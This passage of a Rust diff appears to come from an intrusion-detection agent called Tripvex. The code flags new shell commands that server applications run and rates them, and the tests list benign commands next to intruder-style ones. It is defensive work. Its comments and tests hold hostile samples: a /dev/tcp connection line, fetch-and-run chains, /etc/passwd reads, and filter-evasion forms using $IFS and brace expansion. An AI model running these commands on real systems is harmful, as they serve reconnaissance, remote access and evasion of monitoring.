+            let why = "it runs code from its command line that opens a network connection";
+            code.and_then(|_| sign("network", Says::Enough, why))
+        }
+        _ => None,
+    };
+    match found {
+        Some(s) => {
+            let more = match s.name {
+                "accounts" => " /etc/passwd",
+                "setuid" => " -perm",
+                _ => "",
+            };
+            plain(Some(s), &format!("{}{}", p, more))
+        }
+        None => secrets(p, args, &read)
+            .map(|(s, f)| (s, format!("{} {}", p, clip(&f, 60)).trim().to_string())),
+    }
+}
+
+/// `wget -O x https://... && sh x`: it runs what it has just fetched.
+fn runs_what_it_saved(cmds: &[Cmd]) -> bool {
+    let mut saved: Vec<&str> = Vec::new();
+    for c in cmds {
+        let Some((p, args)) = c.program() else {
+            continue;
+        };
+        let runs =
+            procs::is_shell(base(p)) || is_interpreter(base(p)) || matches!(p, "." | "source");
+        let script = args.iter().find(|a| runs && !a.starts_with('-')).copied();
+        let started = script.or(p.contains('/').then_some(p));
+        if started.is_some_and(|f| saved.contains(&f.trim_start_matches("./"))) {
+            return true;
+        }
+        if matches!(base(p), "curl" | "wget") {
+            saved.extend(args.iter().map(|a| match a.contains("://") {
+                true => base(a),
+                false => a.trim_start_matches("./"),
+            }));
+        }
+    }
+    false
+}
+
+/// Everything in this line that an intruder does.
+fn signs(line: &str, simple: &[Simple]) -> Vec<(Sign, String)> {
+    let mut out: Vec<(Sign, String)> = Vec::new();
+    let texts: Vec<Vec<String>> = simple
+        .iter()
+        .map(|c| {
+            c.words
+                .iter()
+                .map(|w| w.text.to_ascii_lowercase())
+                .collect()
+        })
+        .collect();
+    let all: Vec<Cmd> = simple
+        .iter()
+        .zip(&texts)
+        .map(|(c, t)| Cmd {
+            after: c.after,
+            left: c.left,
+            words: t.iter().map(String::as_str).collect(),
+        })
+        .collect();
+    let program = |c: &Cmd| {
+        c.program()
+            .map_or(String::new(), |(p, _)| base(p).to_string())
+    };
+    for (c, s) in all.iter().zip(simple) {
+        // `exec 5<>/dev/tcp/192.0.2.1/443`
+        let mut after = "";
+        for w in &c.words {
+            let to = after.ends_with(['<', '>', '&']) || w.contains(['<', '>']);
+            if to && (w.contains("/dev/tcp/") || w.contains("/dev/udp/")) {
+                let why = "it opens a network connection from a shell";
+                out.extend(sign("network", Says::Enough, why).map(|s| (s, "/dev/tcp".into())));
+            }
+            after = w;
+        }
+        let at = c
+            .words
+            .iter()
+            .position(|w| !assigns(w) && !AHEAD.contains(&base(w)));
+        let glued = |w: &Word| {
+            let low = w.text.to_ascii_lowercase();
+            w.open && !assigns(&w.text) && ["$ifs", "${ifs"].iter().any(|v| low.find(v) > Some(0))
+        };
+        if at.is_some_and(|i| hides(&s.words[i])) || s.words.iter().any(glued) {
+            let why = "it is written so that a filter does not see which program it runs";
+            let what = at.map_or(String::new(), |i| clip(&s.words[i].text, 40));
+            out.extend(sign("hides", Says::Enough, why).map(|s| (s, what)));
+        }
+        out.extend(sign_of(&c.words));
+    }
+    // (What it says about the network is judged above, word by word.)
+    let quiet = line.to_ascii_lowercase();
+    let quiet = quiet
+        .replace("/dev/tcp/", "")
+        .replace("/dev/udp/", "")
+        .replace("socket", "");
+    let without_chmod: Vec<Cmd> = all
+        .iter()
+        .filter(|c| !makes_program(c))
+        .map(|c| Cmd {
+            after: c.after,
+            words: c.words.clone(),
+            left: c.left,
+        })
+        .collect();
+    for why in commands::odd(&quiet, &all) {
+        let temp = why == "it runs a file from a temp directory";
+        let fetched = why.starts_with("it fetches");
+        // `curl -o /usr/local/bin/yt-dlp ... && chmod a+rx ...`: how some
+        // programs update themselves.
+        let in_temp_too = |c: &Cmd| {
+            c.program().is_some_and(|(p, args)| {
+                in_temp(p) || makes_program(c) && args.iter().any(|a| in_temp(a))
+            })
+        };
+        let runs_it =
+            || commands::odd(&quiet, &without_chmod).contains(&why) || all.iter().any(in_temp_too);
+        let s = match () {
+            _ if temp => sign("temp", Says::Works, why),
+            _ if fetched && !runs_it() => sign(
+                "download",
+                Says::Works,
+                "it fetches a file and makes it a program",
+            ),
+            _ => sign("odd", Says::Enough, why),
+        };
+        let what = all.iter().map(program).find(|p| !p.is_empty() && p != "cd");
+        out.extend(s.map(|s| (s, what.unwrap_or_default())));
+    }
+    if runs_what_it_saved(&all) {
+        let why = "it fetches something and runs it";
+        out.extend(sign("odd", Says::Enough, why).map(|s| (s, "curl or wget".into())));
+    }
+    let mut once = HashSet::new();
+    out.retain(|(s, _)| once.insert(s.name));
+    out
+}
+
+// --------------------------------------------------- the form of a command
+
+/// These are parts of a shell line rather than programs.
+const GLUE: &[&str] = &[
+    "cd", "echo", "printf", "export", "set", "unset", "local", "true", "false", ":", "test", "[",
+    "[[", "exit", "return", "read", "wait", "trap", "umask", "ulimit", "sleep", "fi", "done",
+    "esac", "for", "case", "shift", "{", "}", "break", "continue", "in",
+];
+/// Many tools in one: the first word they are given counts as well.
+const MANY: &[&str] = &[
+    "git",
+    "systemctl",
+    "service",
+    "docker",
+    "podman",
+    "kubectl",
+    "npm",
+    "npx",
+    "yarn",
+    "pip",
+    "apt",
+    "apt-get",
+    "dnf",
+    "yum",
+    "ip",
+    "openssl",
+    "aws",
+    "gcloud",
+    "nmcli",
+];
+const TO_A_HOST: &[&str] = &["curl", "wget", "nc", "ncat", "ssh", "scp", "rsync"];
+const KEY: usize = 120;
+
+/// A path as it is the next time: without dates, numbers and the names that
+/// jobs get at random.
+fn steady(path: &str) -> String {
+    if in_temp(path) {
+        return format!("/{}/...", path.split('/').nth(1).unwrap_or("tmp"));
+    }
+    let random = |c: &str| {
+        let b = c.as_bytes();
+        let turns = b.windows(2);
+        turns
+            .filter(|p| p[0].is_ascii_digit() && p[1].is_ascii_alphabetic())
+            .count()
+            > 1
+    };
+    let parts = path.split('/').map(|c| if random(c) { "#" } else { c });
+    same_program(&parts.collect::<Vec<_>>().join("/"))
+}
+
+/// What one command is remembered by: the program, and as much of what it is
+/// told as makes it another one.
+fn form(words: &[&str]) -> Option<String> {
+    let (words, _) = without_redirections(words);
+    let cmd = Cmd {
+        after: "",
+        words,
+        left: false,
+    };
+    let (p, args) = cmd.program()?;
+    let first = cmd
+        .words
+        .iter()
+        .find(|w| !assigns(w))
+        .copied()
+        .unwrap_or("");
+    let as_root = matches!(base(first), "sudo" | "doas");
+    let name = norm_name(base(p));
+    if GLUE.contains(&name.as_str()) || !name.contains(|c: char| c.is_alphanumeric()) {
+        return None;
+    }
+    let short = match p.contains('/') && !shells::system_path(p) {
+        true => steady(p),
+        // (python3.12, ffmpeg-7.1; but base64 is called that.)
+        false if code::interpreter(&name) => name
+            .trim_end_matches(|c: char| c.is_ascii_digit() || c == '.')
+            .to_string(),
+        false if name.contains(['-', '.']) => without_numbers(&name),
+        false => name.clone(),
+    };
+    let args: Vec<&str> = args.to_vec();
+    let given = match procs::is_shell(&name) {
+        true => Some(code::shell(&args)),
+        false => code::given(&name, &args).map(|(g, _)| g),
+    };
+    let more = match given {
+        Some(Given::Script(s) | Given::Module(s)) => steady(s),
+        Some(Given::Code(o)) => {
+            let at = args.iter().position(|a| a.starts_with(o));
+            let code = at.and_then(|i| args.get(i + 1)).copied().unwrap_or("");
+            format!("-c {}", clip(&without_numbers(code), 60))
+        }
+        Some(_) => String::new(),
+        None if MANY.contains(&name.as_str()) => {
+            let plain = |a: &&&str| {
+                a.starts_with(|c: char| c.is_ascii_lowercase())
+                    && a.bytes().all(|b| b.is_ascii_lowercase() || b == b'-')
+            };
+            args.iter()
+                .find(plain)
+                .map(|a| a.to_string())
+                .unwrap_or_default()
+        }
+        None if TO_A_HOST.contains(&name.as_str()) => {
+            let to = args
+                .iter()
+                .find(|a| a.contains("://") || sends::like_a_host(a));
+            to.map(|a| clip(&sends::host(a), 60)).unwrap_or_default()
+        }
+        None => String::new(),
+    };
+    let sudo = if as_root { "sudo " } else { "" };
+    Some(clip(format!("{}{} {}", sudo, short, more).trim_end(), KEY))
+}
+
+/// The commands of a line in that form, those of a shell in it as well.
+fn forms(simple: &[Simple]) -> Vec<String> {
+    let mut out: Vec<String> = Vec::new();
+    let mut glue = None;
+    for c in simple {
+        let words: Vec<&str> = c.words.iter().map(|w| w.text.as_str()).collect();
+        let found = match inner(&words) {
+            Some(line) => forms_once(&line),
+            None => form(&words).into_iter().collect(),
+        };
+        if found.is_empty() {
+            glue = glue.or_else(|| words.first().map(|w| clip(w, 40)));
+        }
+        out.extend(found);
+    }
+    if out.is_empty() {
+        out.extend(glue);
+    }
+    let mut once = HashSet::new();
+    out.retain(|e| once.insert(e.clone()));
+    out
+}
+
+fn forms_once(line: &str) -> Vec<String> {
+    let of = |c: Simple| {
+        let words: Vec<&str> = c.words.iter().map(|w| w.text.as_str()).collect();
+        form(&words)
+    };
+    split(line).into_iter().filter_map(of).collect()
+}
+
+// ------------------------------------------------------------------ judged
+
+/// What a shell was given.
+#[derive(Debug, PartialEq)]
+enum Task {
+    Line(String),
+    Script(String),
+    /// Nothing: whatever comes in, or is typed.
+    Prompt,
+    /// It was gone before it could be read, but it ran these.
+    Ran(Vec<String>),
+    Unread,
+}
+
+fn task_of(p: &ProcInfo) -> Task {
+    let of = |args: &[&str]| match code::shell(args) {
+        Given::Script(s) => Task::Script(s.to_string()),
+        Given::Code(_) => {
+            let at = args
+                .iter()
+                .position(|a| a.starts_with('-') && !a.starts_with("--") && a.contains('c'));
+            let mut after = args.iter().skip(at.map_or(0, |i| i + 1));
+            let line = after.find(|a| !a.starts_with('-'));
+            line.map_or(Task::Unread, |l| Task::Line(l.to_string()))
+        }
+        _ => Task::Prompt,
+    };
+    if let Some(s) = p.shell.as_deref() {
+        match s.ended_after.as_str() {
+            "" => {}
+            shells::NOT_TOLD | shells::NO_PROGRAM | shells::NO_MAILER => return Task::Unread,
+            ran => {
+                let its_own = ran.lines().filter(|l| !l.ends_with(shells::PERHAPS));
+                let ran: Vec<String> = its_own.take(10).map(str::to_string).collect();
+                return match ran.is_empty() {
+                    true => Task::Unread,
+                    false => Task::Ran(ran),
+                };
+            }
+        }
+        if procs::is_shell(&norm_name(&s.name)) && s.argv.len() > 1 {
+            let args: Vec<&str> = s.argv[1..].iter().map(String::as_str).collect();
+            return of(&args);
+        }
+        if let Some(line) = shells::turned_into(s).filter(|_| !procs::is_shell(&s.name)) {
+            return Task::Line(line);
+        }
+    }
+    if let Some(line) = shells::given(&p.cmdline) {
+        return Task::Line(line.to_string());
+    }
+    let words: Vec<&str> = p.cmdline.split_whitespace().collect();
+    match words.split_first() {
+        Some((sh, args)) if procs::is_shell(norm_name(base(sh)).trim_start_matches('-')) => {
+            // (Without quotes nobody knows where the command ends.)
+            match of(args) {
+                Task::Line(_) => Task::Unread,
+                t => t,
+            }
+        }
+        _ => Task::Unread,
+    }
+}
+
+/// What an application did in this pass that it had not done before.
+struct New<'a> {
+    app: Arc<App>,
+    service: &'a ProcInfo,
+    signs: Vec<(Sign, String, &'a ProcInfo, String)>,
+    /// How it is remembered, what it was, and what the shell was given.
+    ran: Vec<(String, &'a ProcInfo, String)>,
+}
+
+/// How many processes without a known answer are asked in a pass whether they
+/// take connections.
+struct Budget<'a> {
+    left: u32,
+    of: HashMap<&'a str, u32>,
+}
+
+impl<'a> Budget<'a> {
+    fn take(&mut self, user: &'a str) -> bool {
+        let own = self.of.entry(user).or_default();
+        if self.left == 0 || *own >= 4 {
+            return false;
+        }
+        *own += 1;
+        self.left -= 1;
+        true
+    }
+}
+
+impl Apps {
+    /// Judge what has started since the last pass.
+    pub fn judge<'a>(
+        &mut self,
+        cfg: &Config,
+        started: impl Iterator<Item = &'a Captured>,
+        memory: &mut Memory,
+        host: &Host,
+        now: u64,
+        at: Instant,
+    ) -> Vec<Finding> {
+        let mut new: BTreeMap<String, New> = BTreeMap::new();
+        let mut budget = Budget {
+            left: 8,
+            of: HashMap::new(),
+        };
+        for c in started {
+            let Some((app, i, nested)) = self.above(cfg, c, memory, host, now, &mut budget) else {
+                continue;
+            };
+            let service = &c.ancestors[i];
+            // (It is one of those by now: proc.service_shell has it.)
+            if procs::is_service(service, cfg).is_some() {
+                continue;
+            }
+            let n = new.entry(app.id.clone()).or_insert_with(|| New {
+                app,
+                service,
+                signs: Vec::new(),
+                ran: Vec::new(),
+            });
+            one_start(cfg, c, service, i == 0, nested, n);
+        }
+        let day = now / 86_400;
+        let mut out = Vec::new();
+        for (id, mut n) in new {
+            let Memory { apps, daily, .. } = &mut *memory;
+            let known_for = apps.known_for(&id, now);
+            let learns = now < CLOCK_SANE || known_for < LEARN;
+            // (`tell_if` without room: asked, and not noted yet.)
+            let mut is_new = |key: &str| {
+                let mut new = false;
+                apps.ran.tell_if(&id, key, day, || {
+                    new = true;
+                    false
+                });
+                new
+            };
+            let mut once = HashSet::new();
+            n.signs
+                .retain(|(s, ..)| once.insert(s.name) && is_new(&format!("!{}", s.name)));
+            let mut once = HashSet::new();
+            n.ran
+                .retain(|(key, ..)| once.insert(key.clone()) && is_new(key));
+            if learns {
+                for (key, ..) in n.ran.drain(..) {
+                    apps.ran.tell(&id, &key, day);
+                }
+            }
+            // It fetches from one more of many addresses.
+            n.ran.retain(|(key, ..)| {
+                let tool = key.split(' ').next().unwrap_or("");
+                let any = TO_A_HOST.contains(&tool)
+                    && key.contains(' ')
+                    && apps.ran.known(&id, &format!("{} ", tool)) >= ADDRESSES;
+                if any {
+                    apps.ran.tell(&id, key, day);
+                }
+                !any
+            });
+            if n.signs.is_empty() && n.ran.is_empty() {
+                continue;
+            }
+            self.hints
+                .retain(|h| at.saturating_duration_since(h.at) <= TOGETHER);
+            if !learns {
+                for (sign, what, ..) in &n.signs {
+                    let sign = *sign;
+                    if matches!(sign.says, Says::Looks | Says::Works) && self.hints.len() < 256 {
+                        let (app, what) = (id.clone(), what.clone());
+                        self.hints.push_back(Hint {
+                            app,
+                            sign,
+                            what,
+                            at,
+                        });
+                    }
+                }
+            }
+            let hints: Vec<&Hint> = self.hints.iter().filter(|h| h.app == id).collect();
+            let looks = hints.iter().find(|h| h.sign.says == Says::Looks);
+            let pair = looks.and_then(|a| {
+                let b = hints.iter().find(|b| b.sign.name != a.sign.name)?;
+                Some(format!("{} and {}", a.what, b.what))
+            });
+            let weak = n
+                .signs
+                .iter()
+                .any(|(s, ..)| matches!(s.says, Says::Looks | Says::Works));
+            let pair = pair.filter(|_| weak);
+            let enough = n.signs.iter().any(|(s, ..)| s.says == Says::Enough) || pair.is_some();
+            let severity = match enough && !learns {
+                true => Severity::High,
+                false => Severity::Medium,
+            };
+            let most = if severity == Severity::High {
+                10
+            } else {
+                A_DAY
+            };
+            if !daily.room_of(most, RULE, severity, &id, day) {
+                continue;
+            }
+            for (s, ..) in &n.signs {
+                apps.ran.tell(&id, &format!("!{}", s.name), day);
+            }
+            for (key, ..) in &n.ran {
+                apps.ran.tell(&id, key, day);
+            }
+            out.extend(finding(n, severity, pair, learns, known_for));
+        }
+        out
+    }
+
+    /// The application above a start, how far above, and whether a shell or a
+    /// build stands between: what those start is their business.
+    fn above<'a>(
+        &mut self,
+        cfg: &Config,
+        c: &'a Captured,
+        memory: &mut Memory,
+        host: &Host,
+        now: u64,
+        budget: &mut Budget<'a>,
+    ) -> Option<(Arc<App>, usize, bool)> {
+        let mut nested = false;
+        for (i, a) in c.ancestors.iter().enumerate() {
+            if a.pid == c.p.pid {
+                return None;
+            }
+            let id = (a.pid, a.start);
+            let mut app = self.seen.get(&id).cloned().flatten();
+            // It can be younger than the last look.
+            let known = procs::is_shell(&starts::name_of(a)) || starts::launches(a);
+            let system = distributed(a) && !runtime(a);
+            let worth = a.exe.starts_with('/') && !known && !system;
+            if !self.seen.contains_key(&id) && worth && budget.take(&a.user) {
+                let ports = || (host.listens)(a.pid);
+                app = self.ask(cfg, &mut memory.apps, a, &ports, host, now);
+            }
+            if let Some(app) = app {
+                return Some((app, i, nested));
+            }
+            let name = starts::name_of(a);
+            let own = procs::is_shell(&name) || procs::is_shell(&norm_name(&a.name));
+            let builds = own || fresh::builds(a);
+            nested |= builds;
+            let same = c.ancestors.get(i + 1);
+            let same = same.is_some_and(|b| procs::same_file(&a.exe, &b.exe));
+            if !(builds || same || starts::launches(a) || code::interpreter(&name)) {
+                return None;
+            }
+        }
+        None
+    }
+}
+
+/// Note what of this start may be new.
+fn one_start<'a>(
+    cfg: &Config,
+    c: &'a Captured,
+    service: &ProcInfo,
+    direct: bool,
+    nested: bool,
+    new: &mut New<'a>,
+) {
+    let real = starts::behind_loader(&c.p);
+    let p = real.as_ref().unwrap_or(&c.p);
+    if procs::allowed(p, cfg) || procs::allowed(&c.p, cfg) {
+        return;
+    }
+    let name = starts::name_of(p);
+    let shell = [&name, &norm_name(&p.name)]
+        .into_iter()
+        .any(|n| procs::is_shell(n));
+    if !shell {
+        // (proc.suspicious_path has what lies in a temp directory. Arguments
+        // that were not read say nothing.)
+        if p.cmdline.is_empty() || in_temp(&p.exe) {
+            return;
+        }
+        let mut words = vec![starts::called(p)];
+        words.extend(starts::arguments(p).into_iter().map(str::to_string));
+        let word = |text| Word {
+            text,
+            ..Default::default()
+        };
+        let alone = Simple {
+            words: words.into_iter().map(word).collect(),
+            ..Default::default()
+        };
+        let found = signs(&p.cmdline, &[alone]);
+        new.signs.extend(
+            found
+                .into_iter()
+                .map(|(s, what)| (s, what, &c.p, p.cmdline.clone())),
+        );
+        return;
+    }
+    // A shell forks before it runs a command.
+    let copy = c.ancestors.first().is_some_and(|a| {
+        !p.cmdline.is_empty() && (&a.name, &a.exe, &a.cmdline) == (&p.name, &p.exe, &p.cmdline)
+    });
+    let told = norm_name(&p.name);
+    if copy
+        || procs::reverse_shell(&told, &p.cmdline).is_some()
+        || procs::lolbin(&told, &p.cmdline).is_some()
+    {
+        return;
+    }
+    let names = procs::listed_as(service);
+    let command = shells::command_of(p);
+    let allows = |n: &String| match &command {
+        Ok(c) => shells::allowed(c, n, direct, cfg).is_some(),
+        Err(_) => shells::unread_but_likely_known(p, n, direct, cfg),
+    };
+    if names.iter().any(allows) {
+        return;
+    }
+    let mut ran: Vec<String> = Vec::new();
+    let line = match task_of(p) {
+        Task::Line(line) => {
+            let simple = split(&line);
+            let found = signs(&line, &simple).into_iter();
+            new.signs
+                .extend(found.map(|(s, what)| (s, what, &c.p, line.clone())));
+            ran.extend(forms(&simple));
+            line
+        }
+        Task::Script(s) => {
+            if in_temp(&s) {
+                let why = "it runs a file from a temp directory";
+                let s = sign("temp", Says::Works, why);
+                new.signs
+                    .extend(s.map(|s| (s, "sh".into(), &c.p, p.cmdline.clone())));
+            }
+            // (In a system directory it is a program like others.)
+            if !shells::system_path(&s) {
+                ran.push(clip(&format!("sh {}", steady(&s)), KEY));
+            }
+            p.cmdline.clone()
+        }
+        // (`... | sh` in a line: what that starts is looked at by itself.)
+        Task::Prompt if nested && c.pipe.is_some() => return,
+        Task::Prompt => {
+            let why = "it started a shell without a command: somebody may be typing into it";
+            let s = sign("prompt", Says::Enough, why);
+            new.signs
+                .extend(s.map(|s| (s, String::new(), &c.p, p.cmdline.clone())));
+            p.cmdline.clone()
+        }
+        Task::Ran(all) => {
+            let name = |f: &String| clip(&without_numbers(&norm_name(basename(f))), KEY);
+            ran.extend(all.iter().map(name));
+            all.join(", ")
+        }
+        Task::Unread => {
+            ran.push("(not read)".into());
+            String::new()
+        }
+    };
+    if let Some(s) = p.shell.as_deref().filter(|s| !s.env.is_empty()) {
+        let mut names = s.env.clone();
+        names.sort();
+        ran.push(clip(&format!("with {}", names.join(", ")), KEY));
+    }
+    if !nested {
+        new.ran
+            .extend(ran.into_iter().map(|key| (key, &c.p, line.clone())));
+    }
+}
+
+// ----------------------------------------------------------------- the finding
+
+/// `node (server.js)`
+fn called(a: &ProcInfo) -> String {
+    let words: Vec<&str> = a.cmdline.split_whitespace().skip(1).collect();
+    let names = procs::listed_as(a);
+    // (Node.js calls itself "MainThread".)
+    let name = match norm_name(&a.name) == names[0] {
+        true => a.name.clone(),
+        false => names[0].clone(),
+    };
+    let script = match code::given(&starts::name_of(a), &words) {
+        Some((Given::Script(s) | Given::Module(s), _)) => basename(s),
+        _ => "",
+    };
+    let known = script.is_empty() || name.contains(script) || script.starts_with('(');
+    clip(
+        &if known {
+            name
+        } else {
+            format!("{} ({})", name, script)
+        },
+        60,
+    )
+}
+
+fn days(secs: u64) -> String {
+    match secs / 86_400 {
+        0 => "less than a day".into(),
+        1 => "1 day".into(),
+        n => format!("{} days", n),
+    }
+}
+
+fn sentence(why: &str) -> String {
+    let mut c = why.chars();
+    let first = c.next().map(|f| f.to_ascii_uppercase());
+    first.into_iter().chain(c).collect()
+}
+
+fn finding(
+    n: New,
+    severity: Severity,
+    pair: Option<String>,
+    learns: bool,
+    known_for: u64,
+) -> Option<Finding> {
+    let service = n.service;
+    let name = called(service);
+    // The one that says the most.
+    let sign = n.signs.iter().min_by_key(|(s, ..)| match s.says {
+        Says::Enough => 0,
+        Says::Looks => 1,
+        Says::Works => 2,
+        Says::Little => 3,
+    });
+    let (p, command) = match sign {
+        Some((_, _, p, command)) => (*p, command),
+        None => n.ran.first().map(|(_, p, command)| (*p, command))?,
+    };
+    // Never more than the form of it: only the evidence has its passwords
+    // taken out.
+    let ran = |key: &String| match key.split_once(" -c ") {
+        Some((program, _)) => format!("{} -c", program),
+        None => key.clone(),
+    };
+    let what =
+        |list: &mut dyn Iterator<Item = String>| clip(&list.collect::<Vec<_>>().join(", "), 80);
+    let title = match (sign, pair) {
+        (Some((s, ..)), _) if s.name == "prompt" => {
+            format!("{} started a shell without a command (pid {})", name, p.pid)
+        }
+        (Some((s, w, ..)), pair) if s.says == Says::Enough || pair.is_some() => {
+            let w = match pair {
+                Some(both) if s.says != Says::Enough => both,
+                _ => w.clone(),
+            };
+            format!(
+                "{} did what an intruder does first: {} (pid {})",
+                name,
+                clip(&w, 80),
+                p.pid
+            )
+        }
+        (Some((_, w, ..)), _) => {
+            format!(
+                "{} ran a command it has not run before: {} (pid {})",
+                name,
+                clip(w, 80),
+                p.pid
+            )
+        }
+        (None, _) if n.ran.len() == 1 => {
+            let w = what(&mut n.ran.iter().map(|r| ran(&r.0)));
+            format!(
+                "{} ran a command it has not run before: {} (pid {})",
+                name, w, p.pid
+            )
+        }
+        (None, _) => {
+            let w = what(&mut n.ran.iter().map(|r| ran(&r.0)));
+            format!(
+                "{} ran {} commands it has not run before: {} (pid {})",
+                name,
+                n.ran.len(),
+                w,
+                p.pid
+            )
+        }
+    };
+    let mut detail = format!(
+        "The application '{}' (pid {}) takes connections itself ({}). ",
+        name, service.pid, n.app.listens_on
+    );
+    let since = days(known_for);
+    if n.signs.is_empty() {
+        let w = what(&mut n.ran.iter().map(|r| ran(&r.0)));
+        detail.push_str(&format!("It has now started a shell for {}, which it had not done in the {} that Tripvex has known it. Applications run other programs for good reasons, often since an update, so each command is reported once. An intruder who can run code inside the application does the same.", w, since));
+    } else {
+        for (s, ..) in &n.signs {
+            detail.push_str(&format!("{}. ", sentence(s.why)));
+        }
+        detail.push_str(&format!("It had not done that in the {} that Tripvex has known it. Few applications need this; somebody who has just found a way to run commands through one nearly always does it.", since));
+    }
+    if learns {
+        detail.push_str(" This is rated medium, not high: Tripvex has known the application for less than 7 days, and this may be its normal work.");
+    }
+    let key = sign.map_or_else(|| n.ran[0].0.clone(), |(s, ..)| format!("!{}", s.name));
+    let home = match &n.app.home {
+        Home::Unit(u) => u.clone(),
+        Home::Container(id) => format!("container {}", id.chars().take(12).collect::<String>()),
+        Home::System(guest) => guest.clone(),
+    };
+    let commands: Vec<String> = {
+        let all = n
+            .signs
+            .iter()
+            .map(|(.., c)| c)
+            .chain(n.ran.iter().map(|(.., c)| c));
+        let mut once = HashSet::from([command.as_str()]);
+        let more = all.filter(|c| !c.is_empty() && once.insert(c.as_str()));
+        more.take(10)
+            .map(|c| clip(&c.replace('\n', " "), 200))
+            .collect()
+    };
+    let signs: Vec<&str> = n.signs.iter().map(|(s, ..)| s.name).collect();
+    let mut f = procs::base(RULE, severity, title, p)
+        .key(clip(&format!("{}|{}|{}", n.app.id, key, severity), 300))
+        .detail(detail)
+        .ev("service", &service.name)
+        .ev("service_pid", service.pid)
+        .ev("service_exe", &service.exe)
+        .ev("service_cmdline", clip(&service.cmdline, 300))
+        .ev("app", home)
+        .ev("listens_on", &n.app.listens_on)
+        .ev("command", clip(command, 1000))
+        .ev("commands", commands.join("\n"))
+        .ev("signs", signs.join(", "))
+        .ev("known_for", since);
+    f.next_steps = crate::detect::playbook::steps(RULE)
+        .iter()
+        .map(|s| s.to_string())
+        .collect();
+    let entry = shells::command_of(p).ok().and_then(|c| {
+        let name = procs::listed_as(service).swap_remove(0);
+        shells::entry_for(&name, &c).filter(|e| e.len() <= 1000)
+    });
+    if let Some(e) = entry {
+        f = f.ev("allow_entry", &e);
+        f.next_steps.push("Only if you know that the application runs exactly this command and it is reported again: add the text of `allow_entry` in the evidence to agent.toml and restart the agent.".into());
+    }
+    Some(f)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::detect::extended::anything;
+    use crate::detect::extended::starts::tests::p;
+    use tripvex_common::ShellStart;
+
+    const DAY: u64 = 86_400;
+    const NOW: u64 = 1_800_000_000;
+
+    fn signs_of(line: &str) -> Vec<(&'static str, Says)> {
+        let found = signs(line, &split(line)).into_iter();
+        found.map(|(s, _)| (s.name, s.says)).collect()
+    }
+
+    /// What applications really run.
+    const QUIET: &str = r##"
+convert /tmp/in.png /srv/out.png
+TMPDIR=/tmp/work ffmpeg -i rtmp://example.com/live/a -c copy /srv/hls/a.m3u8
+ffmpeg -i "concat:/tmp/a.ts|/tmp/b.ts" -c copy /srv/out.mp4
+ffmpeg -i a -filter_complex "[0:v]scale=1280:720,setsar=1[v];[1:a]anull[a]" out.mp4
+ffmpeg -i 'https://example.com/a?b=1&c=2' -vf "drawtext=text='a;b':x=1" -f hls /srv/x.m3u8 2>&1
+curl -s -d '{"a":1,"b":2}' https://example.com/hook
+curl -s -o /tmp/list.json https://example.com/list.json && jq '.a | .b' /tmp/list.json
+curl --key /home/app/.ssh/id_x https://example.com/
+yt-dlp -o "/tmp/%(id)s.%(ext)s" "https://example.com/watch?v=x&t=1"
+df -h | grep /dev/sda
+who; echo "---"; w
+id -u app
+id -un
+getent passwd 0,1000
+export LC_ALL=C; lscpu; unset LC_ALL
+cat /proc/mounts 2>/dev/null
+cat /proc/cpuinfo | grep Serial
+find /srv/cache -mtime +7 -exec rm {} \;
+find /srv/cache -type f -name '*.ts' -mmin +60 -delete
+find /srv/hls -type f ! -perm 644 -exec chmod 644 {} +
+find /var/www -type d ! -perm 755
+find /srv/shared -type d ! -perm 2775 -exec chmod 2775 {} +
+ssh -i /home/app/.ssh/id_ed25519 deploy@example.com uptime
+ansible-playbook --private-key ~/.ssh/id_ed25519 site.yml
+rclone --sftp-key-file /home/app/.ssh/id_rsa sync a: b:
+GIT_SSH_COMMAND="ssh -i /home/app/.ssh/id_x" git fetch origin
+sudo systemctl restart nginx
+sudo -n reboot
+su postgres -c "pg_dump app"
+su - postgres --command "pg_dump app"
+old=$IFS; IFS=,; set -- $LIST; IFS=$old
+case "$1" in a*) echo a;; b?) echo b;; esac
+for f in /srv/in/*.mp4; do ffprobe "$f"; done
+"$FFMPEG" -i x y
+/usr/bin/node /srv/app/a.js --x={a,b}
+/usr/lib/postgresql/*/bin/pg_dump app
+/opt/jdk*/bin/java -version
+env NODE_ENV=production node a.js
+tar czf /tmp/b.tgz -C /srv data
+systemctl --all --type=service --no-legend 2> /dev/null
+awk '{print $1,$2}' /proc/loadavg
+mysqldump app | gzip > /tmp/x.sql.gz
+mysqldump app order_history
+grep app /etc/passwd
+grep -r '/etc/shadow' /srv/docs
+grep '/dev/tcp/' /srv/docs/bash.txt
+echo '/etc/shadow'
+curl -s 'https://example.com/?q=/etc/shadow'
+curl https://example.com/.bash_history
+cat /data/watch_history.json
+sqlite3 app.db "select count(*) from play_history"
+psql -c "delete from job_history where day < 7"
+rm -f viewer_history.csv
+chmod +x /srv/app/run.sh && /srv/app/run.sh
+openssl enc -aes-256-cbc -d -in /srv/a.enc -out /srv/a
+curl -s https://example.com/a.json | python3 -m json.tool
+echo "it's $(date +%F)" >> /srv/log; ls "$(dirname "$0")"
+x=$(curl -s https://example.com/v); echo "$x"
+curl -fsS https://example.com/health || exit 1
+wget -q https://example.com/geo.mmdb -O /srv/geo.mmdb && mv /srv/geo.mmdb /srv/data/
+while ! nc -z 192.0.2.1 5432; do sleep 1; done
+"##;
+
+    #[test]
+    fn what_applications_run_shows_nothing() {
+        for l in QUIET.lines().filter(|l| !l.is_empty()) {
+            assert_eq!(signs_of(l), [], "{}", l);
+        }
+        // Not enough for more than medium, together with any other of these.
+        for (l, name, says) in [
+            ("curl -L https://example.com/yt-dlp -o /usr/local/bin/yt-dlp && chmod a+rx /usr/local/bin/yt-dlp", "download", Says::Works),
+            ("python3 /tmp/tmpab12/job.py", "temp", Says::Works),
+            ("tar czf cfg.tgz /etc/sudoers.d/app", "secret_name", Says::Little),
+            // A visitor can upload a file of this name, or ask for this path.
+            ("head -c 100 '/data/uploads/.bash_history'", "secret_name", Says::Little),
+            ("cat '/data/uploads/../../etc/shadow'", "secret_name", Says::Little),
+            ("whois '/etc/shadow'", "secret_name", Says::Little),
+            ("cat /srv/app/.env", "secret_name", Says::Little),
+        ] {
+            assert_eq!(signs_of(l), [(name, says)], "{}", l);
+        }
+    }
+
+    #[test]
+    fn what_intruders_run_shows() {
+        for (line, name) in [
+            ("id", "id"),
+            ("id; uname -a; hostname", "id"),
+            ("timeout 5 id", "id"),
+            ("eval 'cd /; id'", "id"),
+            ("echo \"$(id)\"", "id"),
+            ("who\\ami", "hides"),
+            ("cat${IFS}/etc/passwd", "hides"),
+            ("{cat,/etc/passwd}", "hides"),
